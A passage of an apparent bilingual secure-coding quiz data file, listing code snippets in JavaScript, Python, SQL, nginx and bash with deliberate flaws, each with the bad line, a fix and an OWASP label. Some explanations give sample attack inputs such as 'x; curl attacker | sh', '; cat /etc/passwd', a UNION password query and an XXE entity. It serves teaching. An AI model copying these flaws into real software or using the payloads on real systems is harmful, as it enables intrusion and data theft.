+   "async function createInvite(db, classId, createdBy) {",
+   "    const token = Math.random().toString(36).slice(2) + Date.now().toString(36);",
+   "    const hash = crypto.createHash('sha256').update(token).digest('hex');",
+   "    await db.run(",
+   "        'INSERT INTO invites (class_id, token_hash, created_by, expires) VALUES (?, ?, ?, ?)',",
+   "        [classId, hash, createdBy, Date.now() + 7 * 86400000],",
+   "    );",
+   "    return `https://example.com/join?t=${token}`;",
+   "}",
+   "",
+   "module.exports = { createInvite };"
+  ],
+  "bad": 3,
+  "fix": "const token = crypto.randomBytes(24).toString('base64url');",
+  "owasp": "A02:2021 Cryptographic Failures",
+  "name": {
+   "it": "Token prevedibile (Math.random)",
+   "en": "Predictable token (Math.random)"
+  },
+  "why": {
+   "it": "Math.random() non è crittografico: dai valori già visti si può ricostruire lo stato e prevedere i prossimi token di invito.",
+   "en": "Math.random() is not cryptographic: from values already seen the state can be rebuilt and the next invite tokens predicted."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "easy",
+  "lines": [
+   "async function loadComments(postId) {",
+   "    const res = await fetch('/api/comments?post=' + encodeURIComponent(postId));",
+   "    const list = await res.json();",
+   "    const box = $('#comments').empty();",
+   "    for (const c of list) {",
+   "        const item = $('<div class=\"comment\">');",
+   "        $('<strong>').text(c.author).appendTo(item);",
+   "        $('<time>').text(new Date(c.at).toLocaleString()).appendTo(item);",
+   "        $('<p>').html(c.text).appendTo(item);",
+   "        box.append(item);",
+   "    }",
+   "}"
+  ],
+  "bad": 8,
+  "fix": "$('<p>').text(c.text).appendTo(item);",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "Cross-site scripting (XSS) salvato",
+   "en": "Stored cross-site scripting (XSS)"
+  },
+  "why": {
+   "it": "Il testo del commento, scritto da un altro utente, entra con .html(): un commento con <script> gira nel browser di tutti quelli che lo leggono.",
+   "en": "The comment text, written by another user, goes in with .html(): a comment with <script> runs in the browser of everybody who reads it."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "easy",
+  "lines": [
+   "import React from 'react';",
+   "",
+   "export default function ProfileCard({ user }) {",
+   "    if (!user) return null;",
+   "    return (",
+   "        <div className=\"card\">",
+   "            <img src={user.avatarUrl} alt=\"\" width=\"64\" height=\"64\" />",
+   "            <h3>{user.name}</h3>",
+   "            <p className=\"bio\" dangerouslySetInnerHTML={{ __html: user.bio }} />",
+   "            <small>Member since {new Date(user.joined).getFullYear()}</small>",
+   "        </div>",
+   "    );",
+   "}"
+  ],
+  "bad": 8,
+  "fix": "<p className=\"bio\">{user.bio}</p>",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "XSS con dangerouslySetInnerHTML",
+   "en": "XSS through dangerouslySetInnerHTML"
+  },
+  "why": {
+   "it": "La bio scritta dall'utente viene inserita come HTML: React non fa escape dentro dangerouslySetInnerHTML.",
+   "en": "The bio written by the user is inserted as HTML: React does not escape anything inside dangerouslySetInnerHTML."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "hard",
+  "lines": [
+   "const express = require('express');",
+   "const db = require('./db');",
+   "const router = express.Router();",
+   "",
+   "router.get('/orders/:id', requireLogin, async (req, res) => {",
+   "    const id = Number(req.params.id);",
+   "    if (!Number.isInteger(id)) return res.status(400).end();",
+   "    const order = await db.get('SELECT * FROM orders WHERE id = ?', [id]);",
+   "    if (!order) return res.status(404).end();",
+   "    const lines = await db.all('SELECT * FROM order_lines WHERE order_id = ?', [order.id]);",
+   "    res.json({ order, lines });",
+   "});",
+   "",
+   "module.exports = router;"
+  ],
+  "bad": 7,
+  "fix": "const order = await db.get('SELECT * FROM orders WHERE id = ? AND user_id = ?', [id, req.user.id]);",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "IDOR (oggetto di un altro utente)",
+   "en": "IDOR (another user's object)"
+  },
+  "why": {
+   "it": "Il login c'è, ma nessuno controlla di chi sia l'ordine: cambiando il numero nell'URL si leggono gli ordini (e gli indirizzi) degli altri.",
+   "en": "There is a login, but nobody checks whose order it is: changing the number in the URL shows other people's orders (and addresses)."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "easy",
+  "lines": [
+   "import os",
+   "from flask import Flask, request",
+   "",
+   "app = Flask(__name__)",
+   "",
+   "@app.route('/ping')",
+   "def ping():",
+   "    host = request.args.get('host', '')",
+   "    if not host:",
+   "        return 'missing host', 400",
+   "    code = os.system('ping -c 1 ' + host)",
+   "    return 'up' if code == 0 else 'down'"
+  ],
+  "bad": 10,
+  "fix": "code = subprocess.run(['ping', '-c', '1', '--', host], timeout=5).returncode",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "Command injection",
+   "en": "Command injection"
+  },
+  "why": {
+   "it": "L'host arriva dall'utente e finisce in una riga di shell: con \"8.8.8.8; cat /etc/passwd\" parte un secondo comando.",
+   "en": "The host comes from the user and lands in a shell line: \"8.8.8.8; cat /etc/passwd\" starts a second command."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "easy",
+  "lines": [
+   "import hashlib",
+   "import sqlite3",
+   "",
+   "def register(db: sqlite3.Connection, username: str, password: str) -> None:",
+   "    if len(password) < 8:",
+   "        raise ValueError('password too short')",
+   "    if not username.isalnum():",
+   "        raise ValueError('invalid user name')",
+   "    digest = hashlib.md5(password.encode()).hexdigest()",
+   "    db.execute(",
+   "        'INSERT INTO users (name, pw) VALUES (?, ?)',",
+   "        (username, digest),",
+   "    )",
+   "    db.commit()"
+  ],
+  "bad": 8,
+  "fix": "digest = bcrypt.hashpw(password.encode(), bcrypt.gensalt()).decode()",
+  "owasp": "A02:2021 Cryptographic Failures",
+  "name": {
+   "it": "Hash della password debole (MD5)",
+   "en": "Weak password hash (MD5)"
+  },
+  "why": {
+   "it": "MD5 è velocissimo e senza sale: con un database rubato si provano miliardi di password al secondo, e password uguali hanno hash uguali.",
+   "en": "MD5 is very fast and unsalted: with a stolen database billions of passwords per second can be tried, and equal passwords have equal hashes."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "easy",
+  "lines": [
+   "from flask import render_template",
+   "from flask_login import login_required, current_user",
+   "from models import Invoice",
+   "",
+   "@app.route('/invoices/<int:invoice_id>')",
+   "@login_required",
+   "def show_invoice(invoice_id):",
+   "    inv = Invoice.query.filter_by(id=invoice_id).first_or_404()",
+   "    total = sum(line.price for line in inv.lines)",
+   "    return render_template('invoice.html', invoice=inv, total=total)"
+  ],
+  "bad": 7,
+  "fix": "inv = Invoice.query.filter_by(id=invoice_id, owner_id=current_user.id).first_or_404()",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "IDOR (oggetto di un altro utente)",
+   "en": "IDOR (another user's object)"
+  },
+  "why": {
+   "it": "Basta essere loggati: la fattura viene cercata solo per id, quindi /invoices/2, /invoices/3... mostrano le fatture di tutti.",
+   "en": "Being logged in is enough: the invoice is looked up by id only, so /invoices/2, /invoices/3... show everybody's invoices."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "easy",
+  "lines": [
+   "import sqlite3",
+   "from flask import Flask, request, jsonify",
+   "",
+   "app = Flask(__name__)",
+   "",
+   "@app.route('/search')",
+   "def search():",
+   "    q = request.args.get('q', '')[:50]",
+   "    conn = sqlite3.connect('shop.db')",
+   "    cur = conn.cursor()",
+   "    cur.execute(f\"SELECT name, price FROM products WHERE name LIKE '%{q}%'\")",
+   "    rows = cur.fetchall()",
+   "    conn.close()",
+   "    return jsonify([{'name': n, 'price': p} for n, p in rows])"
+  ],
+  "bad": 10,
+  "fix": "cur.execute(\"SELECT name, price FROM products WHERE name LIKE ?\", ('%' + q + '%',))",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "SQL injection",
+   "en": "SQL injection"
+  },
+  "why": {
+   "it": "La f-string mette il testo cercato dentro la query: con ' UNION SELECT username, password FROM users -- si leggono gli utenti.",
+   "en": "The f-string puts the search text into the query: ' UNION SELECT username, password FROM users -- reads the users."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "hard",
+  "lines": [
+   "import base64",
+   "import json",
+   "import pickle",
+   "from flask import Flask, request, render_template",
+   "",
+   "app = Flask(__name__)",
+   "",
+   "@app.route('/dashboard')",
+   "def dashboard():",
+   "    raw = request.cookies.get('prefs')",
+   "    prefs = {'theme': 'light', 'lang': 'en'}",
+   "    if raw:",
+   "        prefs = pickle.loads(base64.b64decode(raw))",
+   "    theme = 'dark' if prefs.get('theme') == 'dark' else 'light'",
+   "    return render_template('dashboard.html', theme=theme)"
+  ],
+  "bad": 12,
+  "fix": "prefs = json.loads(base64.b64decode(raw))",
+  "owasp": "A08:2021 Software and Data Integrity Failures",
+  "name": {
+   "it": "Deserializzazione insicura (pickle)",
+   "en": "Insecure deserialization (pickle)"
+  },
+  "why": {
+   "it": "pickle.loads() su dati che arrivano dal client esegue codice: un cookie preparato con __reduce__ lancia un comando sul server.",
+   "en": "pickle.loads() on data from the client runs code: a cookie crafted with __reduce__ starts a command on the server."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "hard",
+  "lines": [
+   "import yaml",
+   "from flask import Flask, request, jsonify",
+   "",
+   "app = Flask(__name__)",
+   "ALLOWED = {'name', 'steps', 'schedule'}",
+   "",
+   "@app.route('/pipelines', methods=['POST'])",
+   "@login_required",
+   "def upload_pipeline():",
+   "    if len(request.data) > 100_000:",
+   "        return 'too big', 413",
+   "    config = yaml.load(request.data, Loader=yaml.Loader)",
+   "    if not isinstance(config, dict) or not set(config) <= ALLOWED:",
+   "        return 'invalid pipeline', 400",
+   "    save_pipeline(current_user.id, config)",
+   "    return jsonify(ok=True)"
+  ],
+  "bad": 11,
+  "fix": "config = yaml.safe_load(request.data)",
+  "owasp": "A08:2021 Software and Data Integrity Failures",
+  "name": {
+   "it": "YAML caricato in modo insicuro",
+   "en": "Unsafe YAML loading"
+  },
+  "why": {
+   "it": "yaml.load con il Loader completo può costruire oggetti Python qualsiasi (!!python/object/apply) e quindi eseguire codice.",
+   "en": "yaml.load with the full Loader can build any Python object (!!python/object/apply) and so run code."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "easy",
+  "lines": [
+   "from flask import Flask",
+   "from routes import register_routes",
+   "import os",
+   "",
+   "app = Flask(__name__)",
+   "app.config['SECRET_KEY'] = os.environ['SECRET_KEY']",
+   "app.config['SESSION_COOKIE_SECURE'] = True",
+   "app.config['SESSION_COOKIE_HTTPONLY'] = True",
+   "register_routes(app)",
+   "",
+   "if __name__ == '__main__':",
+   "    # started like this on the production server",
+   "    app.run(host='0.0.0.0', port=8000, debug=True)"
+  ],
+  "bad": 12,
+  "fix": "app.run(host='0.0.0.0', port=8000, debug=False)",
+  "owasp": "A05:2021 Security Misconfiguration",
+  "name": {
+   "it": "Modalità debug in produzione",
+   "en": "Debug mode in production"
+  },
+  "why": {
+   "it": "Con debug=True, Flask mostra il debugger interattivo: chi provoca un errore può eseguire codice Python sul server dalla pagina.",
+   "en": "With debug=True Flask shows the interactive debugger: anyone who triggers an error can run Python code on the server from the page."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "easy",
+  "lines": [
+   "# settings.py (production)",
+   "import os",
+   "from pathlib import Path",
+   "",
+   "BASE_DIR = Path(__file__).resolve().parent.parent",
+   "DEBUG = False",
+   "ALLOWED_HOSTS = ['shop.example.com']",
+   "SECRET_KEY = 'k3#p9!vq2x$7m@l0w5zr8t&fhy1ub4nd6ec*gsoa'",
+   "SESSION_COOKIE_SECURE = True",
+   "CSRF_COOKIE_SECURE = True",
+   "SECURE_HSTS_SECONDS = 31536000",
+   "DATABASES = {",
+   "    'default': {",
+   "        'ENGINE': 'django.db.backends.postgresql',",
+   "        'NAME': 'shop',",
+   "        'HOST': os.environ.get('DB_HOST', 'localhost'),",
+   "    }",
+   "}"
+  ],
+  "bad": 7,
+  "fix": "SECRET_KEY = os.environ['DJANGO_SECRET_KEY']",
+  "owasp": "A07:2021 Identification and Authentication Failures",
+  "name": {
+   "it": "Chiave segreta nel codice",
+   "en": "Secret key in the code"
+  },
+  "why": {
+   "it": "SECRET_KEY firma sessioni e token: scritta nel sorgente, chi vede il repository può creare sessioni valide per qualsiasi utente.",
+   "en": "SECRET_KEY signs sessions and tokens: written in the source, anyone who sees the repository can forge valid sessions for any user."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "hard",
+  "lines": [
+   "import os",
+   "import requests",
+   "",
+   "URL = 'https://api.payments.example/v1/refunds'",
+   "",
+   "def refund(order_id: int, cents: int) -> bool:",
+   "    headers = {'Authorization': 'Bearer ' + os.environ['PAY_API_KEY']}",
+   "    payload = {'order': order_id, 'amount': cents}",
+   "    r = requests.post(URL, json=payload, headers=headers, timeout=10, verify=False)",
+   "    if r.status_code != 200:",
+   "        log_error('refund failed', order_id, r.status_code)",
+   "        return False",
+   "    return r.json().get('status') == 'ok'"
+  ],
+  "bad": 8,
+  "fix": "r = requests.post(URL, json=payload, headers=headers, timeout=10)",
+  "owasp": "A02:2021 Cryptographic Failures",
+  "name": {
+   "it": "Certificato TLS non verificato",
+   "en": "TLS certificate not verified"
+  },
+  "why": {
+   "it": "verify=False accetta qualsiasi certificato: chi sta in mezzo (Wi-Fi, proxy) legge e cambia la richiesta, compresa la chiave API.",
+   "en": "verify=False accepts any certificate: anyone in the middle (Wi-Fi, proxy) can read and change the request, API key included."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "hard",
+  "lines": [
+   "from flask import Flask, request, render_template_string",
+   "",
+   "app = Flask(__name__)",
+   "",
+   "@app.route('/hello')",
+   "def hello():",
+   "    name = request.args.get('name', 'world')",
+   "    if len(name) > 40:",
+   "        return 'name too long', 400",
+   "    return render_template_string('<h1>Hello ' + name + '!</h1>')",
+   "",
+   "if __name__ == '__main__':",
+   "    app.run()"
+  ],
+  "bad": 9,
+  "fix": "return render_template_string('<h1>Hello {{ name }}!</h1>', name=name)",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "Server-side template injection (SSTI)",
+   "en": "Server-side template injection (SSTI)"
+  },
+  "why": {
+   "it": "Il nome diventa parte del template: {{ config }} o {{ \"\".__class__... }} vengono eseguiti da Jinja, fino all'esecuzione di codice.",
+   "en": "The name becomes part of the template: {{ config }} or {{ \"\".__class__... }} are run by Jinja, up to code execution."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "hard",
+  "lines": [
+   "import os",
+   "from flask import Flask, request, send_file, abort",
+   "",
+   "app = Flask(__name__)",
+   "UPLOADS = '/srv/app/uploads'",
+   "",
+   "@app.route('/files')",
+   "@login_required",
+   "def get_file():",
+   "    name = request.args.get('f', '')",
+   "    if not name:",
+   "        abort(400)",
+   "    return send_file(os.path.join(UPLOADS, name))"
+  ],
+  "bad": 12,
+  "fix": "return send_from_directory(UPLOADS, name)",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Path traversal",
+   "en": "Path traversal"
+  },
+  "why": {
+   "it": "os.path.join con un nome che inizia per / o contiene ../ esce da UPLOADS: ?f=../../app/config.py scarica il codice del sito.",
+   "en": "os.path.join with a name starting with / or holding ../ leaves UPLOADS: ?f=../../app/config.py downloads the site's code."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "hard",
+  "lines": [
+   "import subprocess",
+   "from flask import Flask, request, jsonify",
+   "",
+   "app = Flask(__name__)",
+   "REPO = '/srv/repos/site'",
+   "",
+   "@app.route('/commits')",
+   "@login_required",
+   "def commits():",
+   "    author = request.args.get('author', '')[:60]",
+   "    out = subprocess.run(f'git log --oneline -n 20 --author=\"{author}\"', shell=True, cwd=REPO, capture_output=True, text=True, timeout=10)",
+   "    if out.returncode != 0:",
+   "        return jsonify(error='git failed'), 500",
+   "    return jsonify(lines=out.stdout.splitlines())"
+  ],
+  "bad": 10,
+  "fix": "out = subprocess.run(['git', 'log', '--oneline', '-n', '20', '--author=' + author], cwd=REPO, capture_output=True, text=True, timeout=10)",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "Command injection (shell=True)",
+   "en": "Command injection (shell=True)"
+  },
+  "why": {
+   "it": "Con shell=True la stringa passa alla shell: un autore come \"x; curl attaccante | sh\" lancia comandi.",
+   "en": "With shell=True the string goes to the shell: an author like \"x; curl attacker | sh\" runs commands."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "hard",
+  "lines": [
+   "import random",
+   "import string",
+   "import time",
+   "",
+   "CHARS = string.ascii_letters + string.digits",
+   "",
+   "def start_email_check(db, user_id: int, email: str) -> None:",
+   "    token = ''.join(random.choice(CHARS) for _ in range(32))",
+   "    db.execute(",
+   "        'INSERT INTO email_checks (user_id, email, token, expires) VALUES (?, ?, ?, ?)',",
+   "        (user_id, email, token, int(time.time()) + 3600),",
+   "    )",
+   "    db.commit()",
+   "    send_mail(email, 'Confirm your address', f'https://example.com/confirm?t={token}')"
+  ],
+  "bad": 7,
+  "fix": "token = secrets.token_urlsafe(32)",
+  "owasp": "A02:2021 Cryptographic Failures",
+  "name": {
+   "it": "Token prevedibile (random)",
+   "en": "Predictable token (random)"
+  },
+  "why": {
+   "it": "Il modulo random non è crittografico (Mersenne Twister): i token di verifica si possono prevedere. Per i segreti c'è il modulo secrets.",
+   "en": "The random module is not cryptographic (Mersenne Twister): the verification tokens can be predicted. Secrets need the secrets module."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "hard",
+  "lines": [
+   "import tarfile",
+   "import tempfile",
+   "from pathlib import Path",
+   "",
+   "def import_theme(upload_path: str, theme_id: int) -> Path:",
+   "    dest = Path('/srv/app/themes') / str(theme_id)",
+   "    dest.mkdir(parents=True, exist_ok=True)",
+   "    with tarfile.open(upload_path, 'r:gz') as tar:",
+   "        if len(tar.getmembers()) > 500:",
+   "            raise ValueError('too many files')",
+   "        tar.extractall(dest)",
+   "    return dest"
+  ],
+  "bad": 10,
+  "fix": "tar.extractall(dest, filter='data')",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Archivio che scrive fuori dalla cartella (zip slip)",
+   "en": "Archive writing outside the folder (zip slip)"
+  },
+  "why": {
+   "it": "extractall() senza filtro accetta nomi come ../../home/app/.ssh/authorized_keys: un archivio caricato sovrascrive file fuori da dest.",
+   "en": "extractall() with no filter accepts names like ../../home/app/.ssh/authorized_keys: an uploaded archive overwrites files outside dest."
+  }
+ },
+ {
+  "lang": "python",
+  "level": "hard",
+  "lines": [
+   "from lxml import etree",
+   "from flask import Flask, request, jsonify",
+   "",
+   "app = Flask(__name__)",
+   "",
+   "@app.route('/import', methods=['POST'])",
+   "@login_required",
+   "def import_products():",
+   "    parser = etree.XMLParser(resolve_entities=True)",
+   "    root = etree.fromstring(request.data, parser)",
+   "    names = [p.findtext('name') for p in root.iter('product')]",
+   "    return jsonify(imported=len(names), names=names[:10])"
+  ],
+  "bad": 8,
+  "fix": "parser = etree.XMLParser(resolve_entities=False, no_network=True)",
+  "owasp": "A05:2021 Security Misconfiguration",
+  "name": {
+   "it": "XML External Entity (XXE)",
+   "en": "XML External Entity (XXE)"
+  },
+  "why": {
+   "it": "Con resolve_entities=True un file XML con <!ENTITY x SYSTEM \"file:///etc/passwd\"> fa leggere al server i suoi file e li rimanda indietro.",
+   "en": "With resolve_entities=True an XML file with <!ENTITY x SYSTEM \"file:///etc/passwd\"> makes the server read its own files and send them back."
+  }
+ },
+ {
+  "lang": "sql",
+  "level": "hard",
+  "lines": [
+   "DELIMITER //",
+   "CREATE PROCEDURE find_customer(IN p_name VARCHAR(100))",
+   "BEGIN",
+   "    IF p_name IS NULL OR p_name = '' THEN",
+   "        SIGNAL SQLSTATE '45000' SET MESSAGE_TEXT = 'empty name';",
+   "    END IF;",
+   "    SET @q = CONCAT('SELECT id, name, city FROM customers WHERE name = ''', p_name, '''');",
+   "    PREPARE stmt FROM @q;",
+   "    EXECUTE stmt;",
+   "    DEALLOCATE PREPARE stmt;",
+   "END //",
+   "DELIMITER ;"
+  ],
+  "bad": 6,
+  "fix": "SET @q = 'SELECT id, name, city FROM customers WHERE name = ?'; SET @n = p_name;  -- then EXECUTE stmt USING @n",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "SQL injection in una stored procedure",
+   "en": "SQL injection in a stored procedure"
+  },
+  "why": {
+   "it": "Anche dentro il database, comporre la query con CONCAT mette il parametro nel codice SQL: un nome con un apice cambia la query.",
+   "en": "Even inside the database, building the query with CONCAT puts the parameter into the SQL code: a name with a quote changes the query."
+  }
+ },
+ {
+  "lang": "sql",
+  "level": "easy",
+  "lines": [
+   "-- Database setup for the shop web app (the deploy tool fills in the password)",
+   "CREATE DATABASE shop CHARACTER SET utf8mb4;",
+   "CREATE USER 'shop_web'@'10.0.0.%' IDENTIFIED BY '${APP_DB_PASSWORD}';",
+   "CREATE TABLE shop.products (",
+   "    id INT AUTO_INCREMENT PRIMARY KEY,",
+   "    name VARCHAR(100) NOT NULL,",
+   "    price_cents INT NOT NULL",
+   ");",
+   "CREATE TABLE shop.orders (",
+   "    id INT AUTO_INCREMENT PRIMARY KEY,",
+   "    product_id INT NOT NULL REFERENCES shop.products(id),",
+   "    created_at DATETIME DEFAULT CURRENT_TIMESTAMP",
+   ");",
+   "GRANT ALL PRIVILEGES ON *.* TO 'shop_web'@'10.0.0.%' WITH GRANT OPTION;",
+   "FLUSH PRIVILEGES;"
+  ],
+  "bad": 13,
+  "fix": "GRANT SELECT, INSERT, UPDATE, DELETE ON shop.* TO 'shop_web'@'10.0.0.%';",
+  "owasp": "A05:2021 Security Misconfiguration",
+  "name": {
+   "it": "Privilegi eccessivi",
+   "en": "Too many privileges"
+  },
+  "why": {
+   "it": "L'utente del sito ha tutti i permessi su tutti i database (e può darli ad altri): una SQL injection nel sito diventa il controllo dell'intero server.",
+   "en": "The web app user has every privilege on every database (and can grant them): one SQL injection in the site becomes control of the whole server."
+  }
+ },
+ {
+  "lang": "sql",
+  "level": "easy",
+  "lines": [
+   "-- install.sql: first setup of the school portal",
+   "CREATE TABLE users (",
+   "    id INTEGER PRIMARY KEY,",
+   "    name TEXT NOT NULL UNIQUE,",
+   "    pw_hash TEXT NOT NULL,",
+   "    role TEXT NOT NULL DEFAULT 'student'",
+   ");",
+   "CREATE TABLE marks (",
+   "    id INTEGER PRIMARY KEY,",
+   "    user_id INTEGER NOT NULL REFERENCES users(id),",
+   "    subject TEXT NOT NULL,",
+   "    mark REAL NOT NULL",
+   ");",
+   "CREATE INDEX marks_user ON marks(user_id);",
+   "INSERT INTO users (name, pw_hash, role) VALUES ('admin', 'admin123', 'admin');"
+  ],
+  "bad": 14,
+  "fix": "-- no default admin: the installer asks for a password and stores only its bcrypt hash",
+  "owasp": "A07:2021 Identification and Authentication Failures",
+  "name": {
+   "it": "Credenziali predefinite",
+   "en": "Default credentials"
+  },
+  "why": {
+   "it": "Lo script crea un admin con password nota (e in chiaro): è la prima cosa che un attaccante prova su ogni installazione.",
+   "en": "The script creates an admin with a well-known (plain text) password: the first thing an attacker tries on every installation."
+  }
+ },
+ {
+  "lang": "sql",
+  "level": "hard",
+  "lines": [
+   "-- PostgreSQL: every app user connects as role \"app\" and sets app.user_id",
+   "CREATE TABLE notes (",
+   "    id SERIAL PRIMARY KEY,",
+   "    owner_id INT NOT NULL,",
+   "    body TEXT NOT NULL,",
+   "    created_at TIMESTAMPTZ DEFAULT now()",
+   ");",
+   "ALTER TABLE notes ENABLE ROW LEVEL SECURITY;",
+   "ALTER TABLE notes FORCE ROW LEVEL SECURITY;",
+   "CREATE POLICY own_notes ON notes FOR SELECT USING (true);",
+   "CREATE POLICY write_own ON notes FOR INSERT",
+   "    WITH CHECK (owner_id = current_setting('app.user_id')::int);",
+   "GRANT SELECT, INSERT ON notes TO app;"
+  ],
+  "bad": 9,
+  "fix": "CREATE POLICY own_notes ON notes FOR SELECT USING (owner_id = current_setting('app.user_id')::int);",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Row level security che lascia passare tutto",
+   "en": "Row level security that lets everything through"
+  },
+  "why": {
+   "it": "La policy è USING (true): la sicurezza per riga è accesa ma ogni utente vede le note di tutti.",
+   "en": "The policy is USING (true): row level security is on, but every user sees everybody's notes."
+  }
+ },
+ {
+  "lang": "nginx",
+  "level": "hard",
+  "lines": [
+   "server {",
+   "    listen 443 ssl;",
+   "    server_name api.example.com;",
+   "    ssl_certificate /etc/ssl/api.pem;",
+   "    ssl_certificate_key /etc/ssl/api.key;",
+   "",
+   "    location /api/ {",
+   "        add_header Access-Control-Allow-Origin $http_origin always;",
+   "        add_header Access-Control-Allow-Credentials true always;",
+   "        add_header Vary Origin always;",
+   "        proxy_pass http://127.0.0.1:3000;",
+   "    }",
+   "}"
+  ],
+  "bad": 7,
+  "fix": "add_header Access-Control-Allow-Origin https://app.example.com always;",
+  "owasp": "A05:2021 Security Misconfiguration",
+  "name": {
+   "it": "CORS che rimanda qualsiasi origine",
+   "en": "CORS reflecting any origin"
+  },
+  "why": {
+   "it": "L'header Origin viene ricopiato così com'è insieme a Allow-Credentials: qualsiasi sito può chiamare l'API con i cookie dell'utente e leggere la risposta.",
+   "en": "The Origin header is copied back as it is, together with Allow-Credentials: any site can call the API with the user's cookies and read the answer."
+  }
+ },
+ {
+  "lang": "nginx",
+  "level": "easy",
+  "lines": [
+   "server {",
+   "    listen 443 ssl http2;",
+   "    server_name www.example.com;",
+   "    root /var/www/site;",
+   "",
+   "    ssl_certificate /etc/letsencrypt/live/example.com/fullchain.pem;",
+   "    ssl_certificate_key /etc/letsencrypt/live/example.com/privkey.pem;",
+   "    ssl_protocols SSLv3 TLSv1 TLSv1.1 TLSv1.2;",
+   "    ssl_prefer_server_ciphers on;",
+   "    add_header Strict-Transport-Security \"max-age=31536000\" always;",
+   "",
+   "    location / {",
+   "        try_files $uri $uri/ =404;",
+   "    }",
+   "}"
+  ],
+  "bad": 7,
+  "fix": "ssl_protocols TLSv1.2 TLSv1.3;",
+  "owasp": "A02:2021 Cryptographic Failures",
+  "name": {
+   "it": "Protocolli TLS vecchi",
+   "en": "Old TLS protocols"
+  },
+  "why": {
+   "it": "SSLv3, TLS 1.0 e 1.1 sono rotti o deprecati (POODLE, BEAST): un attaccante può forzare la connessione su quelli.",
+   "en": "SSLv3, TLS 1.0 and 1.1 are broken or deprecated (POODLE, BEAST): an attacker can push the connection down to them."
+  }
+ },
+ {
+  "lang": "nginx",
+  "level": "hard",
+  "lines": [
+   "server {",
+   "    listen 443 ssl;",
+   "    server_name shop.example.com;",
+   "    ssl_certificate /etc/ssl/shop.pem;",
+   "    ssl_certificate_key /etc/ssl/shop.key;",
+   "",
+   "    location /static {",
+   "        alias /var/www/static/;",
+   "        expires 30d;",
+   "    }",
+   "",
+   "    location / {",
+   "        proxy_pass http://127.0.0.1:8000;",
+   "        proxy_set_header Host $host;",
+   "    }",
+   "}"
+  ],
+  "bad": 6,
+  "fix": "location /static/ {",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Alias senza barra (path traversal)",
+   "en": "Alias without a slash (path traversal)"
+  },
+  "why": {
+   "it": "location /static senza barra finale, con alias che finisce con /: la richiesta /static../app/.env diventa /var/www/static/../app/.env.",
+   "en": "location /static without a trailing slash, with an alias ending in /: the request /static../app/.env becomes /var/www/static/../app/.env."
+  }
+ },
+ {
+  "lang": "nginx",
+  "level": "easy",
+  "lines": [
+   "server {",
+   "    listen 443 ssl;",
+   "    server_name files.example.com;",
+   "    ssl_certificate /etc/ssl/files.pem;",
+   "    ssl_certificate_key /etc/ssl/files.key;",
+   "    root /srv/files;",
+   "",
+   "    location /receipts/ {",
+   "        autoindex on;",
+   "        add_header X-Content-Type-Options nosniff;",
+   "        types { application/pdf pdf; }",
+   "        default_type application/octet-stream;",
+   "    }",
+   "}"
+  ],
+  "bad": 8,
+  "fix": "autoindex off;",
+  "owasp": "A05:2021 Security Misconfiguration",
+  "name": {
+   "it": "Elenco dei file visibile",
+   "en": "Directory listing on"
+  },
+  "why": {
+   "it": "autoindex mostra l'elenco di tutti i file caricati: chiunque trova le ricevute e i documenti degli altri senza conoscere il nome.",
+   "en": "autoindex shows the list of every uploaded file: anybody finds other people's receipts and documents without knowing the names."
+  }
+ },
+ {
+  "lang": "bash",
+  "level": "easy",
+  "lines": [
+   "#!/bin/bash",
+   "# nightly dump of the database",
+   "set -euo pipefail",
+   "DB=shop",
+   "OUT=/var/backups/db",
+   "mkdir -p \"$OUT\"",
+   "chmod 700 \"$OUT\"",
+   "mysqldump -u backup -pS3cretPassw0rd \"$DB\" | gzip > \"$OUT/$DB-$(date +%F).sql.gz\"",
+   "find \"$OUT\" -name '*.sql.gz' -mtime +14 -delete",
+   "echo \"backup done\""
+  ],
+  "bad": 7,
+  "fix": "mysqldump --defaults-extra-file=/etc/backup/my.cnf \"$DB\" | gzip > \"$OUT/$DB-$(date +%F).sql.gz\"",
+  "owasp": "A07:2021 Identification and Authentication Failures",
+  "name": {
+   "it": "Password nella riga di comando",
+   "en": "Password on the command line"
+  },
+  "why": {
+   "it": "La password è scritta nello script e passata con -p: la vede chi legge lo script e chiunque guardi la lista dei processi (ps).",
+   "en": "The password is written in the script and passed with -p: anyone reading the script, or looking at the process list (ps), sees it."
+  }
+ },
+ {
+  "lang": "bash",
+  "level": "hard",
+  "lines": [
+   "#!/bin/bash",
+   "# report.sh FIELD — one column of the access log, most frequent first",
+   "# called by the admin web panel with the value typed in the form",
+   "set -euo pipefail",
+   "LOG=/var/log/nginx/access.log",
+   "field=\"${1:-1}\"",
+   "if [ -z \"$field\" ]; then",
+   "    echo \"usage: report.sh FIELD\" >&2",
+   "    exit 1",
+   "fi",
+   "eval \"awk '{print \\$$field}' $LOG\" | sort | uniq -c | sort -rn | head -20"
+  ],
+  "bad": 10,
